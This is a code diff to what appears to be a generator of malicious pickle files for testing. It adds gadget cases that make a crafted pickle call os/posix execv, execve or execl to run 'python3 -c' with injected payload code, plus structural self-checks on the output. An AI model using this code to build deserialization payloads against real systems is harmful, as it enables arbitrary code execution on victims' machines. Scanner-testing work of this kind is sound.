@@ -41,6 +41,10 @@ def _structurally_sane(pkl_bytes: bytes) -> bool:
         return False
     if sum(1 for op, _ in parsed if op.name == "STOP") != 1:
         return False
+    # Documented constraint 4: the root must parse to a dict (checked statically).
+    from pipeline.root_check import root_is_dict
+    if not root_is_dict(pkl_bytes):
+        return False
     proto_positions = [i for i, (op, _a) in enumerate(parsed) if op.name == "PROTO"]
     if proto_positions and (len(proto_positions) > 1 or proto_positions[0] != 0):
         return False
@@ -324,9 +328,18 @@ class CandidateGenerator:
             args = (expr_payload,)
         elif module == "numpy.testing._private.utils" and name == "runstring":
             args = (payload_code, {})
-        elif module == "posix" and name == "execv":
+        elif module in ("posix", "os") and name in ("execv", "execvp"):
             # execv(path, argv): run python3 with -c so the payload executes.
-            args = ("/usr/bin/env", ("python3", "-c", payload_code))
+            args = ("/usr/bin/python3", ("python3", "-c", payload_code))
+        elif module in ("posix", "os") and name == "execve":
+            # execve(path, argv, env): an empty env mapping is valid.
+            args = ("/usr/bin/python3", ("python3", "-c", payload_code), {})
+        elif module in ("posix", "os") and name in ("execl", "execlp"):
+            # execl(path, *argv): vararg form of execv.
+            args = ("/usr/bin/python3", "python3", "-c", payload_code)
+        elif module == "urllib.request" and name == "urlopen":
+            # urlopen takes a URL, not code; no inline-code form exists.
+            raise ValueError(f"unsupported callable for inline payload: {module}.{name}")
         elif module == "runpy" and name == "run_module":
             # run_module(name) cannot execute arbitrary inline code via a module
             # name; skip these candidates entirely so validity stays meaningful.
@@ -524,7 +537,10 @@ class CandidateGenerator:
             if _structurally_sane(malicious_pkl):
                 break
             if attack_family != "gadget":
-                break  # template families are deterministic; retry won't help
+                # Template families are deterministic, so a retry cannot help.
+                # Reject the candidate rather than emit a stream that cannot
+                # load; the caller resamples.
+                raise ValueError("template candidate failed structural self-check")
             malicious_pkl = self.mutate_pickle_bytes(
                 pkl_bytes=base_pkl,
                 payload_code=payload_code,
